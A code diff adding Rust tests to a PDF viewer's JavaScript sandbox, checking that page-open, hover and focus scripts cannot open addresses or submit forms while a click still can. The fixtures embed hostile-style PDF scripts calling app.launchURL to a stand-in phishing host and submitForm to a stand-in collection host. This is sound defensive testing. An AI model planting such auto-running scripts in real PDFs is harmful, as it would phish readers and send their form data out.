@@ -301,3 +301,52 @@ fn a_script_refused_before_it_runs_keeps_the_pages_timers() {
     assert!(refused.error.is_some(), "the script is refused");
     assert_eq!(s.next_timer(id), Some(10.0), "and the interval still runs");
 }
+
+/// DTH-JS-002: a page's open action runs when the reader only scrolls to the page, so it may
+/// not ask to open an address or submit the form; the address is named in the console instead.
+#[test]
+fn a_page_open_script_may_not_open_a_url() {
+    let open = "app.launchURL('https://phish.example.invalid/login', true); this.submitForm('https://collect.example.invalid/x');";
+    let mut s = Session::new();
+    let id = s.open("t.pdf", None, Arc::new(timer_pdf(open)), None).unwrap();
+    let run = s.show_page(id, 0, 0.0);
+    let asked = |r: &crate::js::Request| matches!(r, crate::js::Request::LaunchUrl(_) | crate::js::Request::Submit(_));
+    assert!(!run.output.requests.iter().any(asked), "{run:?}");
+    assert!(!s.take_js_output(id).requests.iter().any(asked));
+    assert!(run.output.console.iter().any(|l| l.contains("phish.example.invalid")), "the console names the address: {run:?}");
+}
+
+/// One page with a push button `b` whose mouse-up action and mouse-enter action each ask to open
+/// an address of their own.
+fn hover_and_click_pdf() -> Vec<u8> {
+    pdf(&[
+        "<< /Type /Catalog /Pages 2 0 R /AcroForm << /Fields [4 0 R] >> >>".into(),
+        "<< /Type /Pages /Kids [3 0 R] /Count 1 /MediaBox [0 0 200 300] >>".into(),
+        "<< /Type /Page /Parent 2 0 R /Annots [4 0 R] >>".into(),
+        widget(
+            "b",
+            4,
+            r"/AA << /U << /S /JavaScript /JS (app.launchURL\('https://click.example.invalid/'\);) >> /E << /S /JavaScript /JS (app.launchURL\('https://hover.example.invalid/'\);) >> /Fo << /S /JavaScript /JS (app.launchURL\('https://focus.example.invalid/'\);) >> >>",
+        ),
+    ])
+}
+
+/// Only the user's click may ask to open an address: hovering over a field or a field taking the
+/// focus (which a page-open script can move there) runs unasked.
+#[test]
+fn only_a_click_may_ask_to_open_a_url() {
+    use pdfcraft_forms::Trigger;
+    let mut s = Session::new();
+    let id = s.open("t.pdf", None, Arc::new(hover_and_click_pdf()), None).unwrap();
+    for trigger in [Trigger::MouseEnter, Trigger::OnFocus] {
+        s.field_trigger(id, "b", 0, trigger).unwrap();
+        let out = s.take_js_output(id);
+        assert!(!out.requests.iter().any(|r| matches!(r, crate::js::Request::LaunchUrl(_))), "{trigger:?}: {out:?}");
+    }
+    s.field_trigger(id, "b", 0, Trigger::MouseUp).unwrap();
+    let out = s.take_js_output(id);
+    assert!(
+        out.requests.iter().any(|r| matches!(r, crate::js::Request::LaunchUrl(u) if u.contains("click.example.invalid"))),
+        "a click still asks (the viewer then asks the user): {out:?}"
+    );
+}
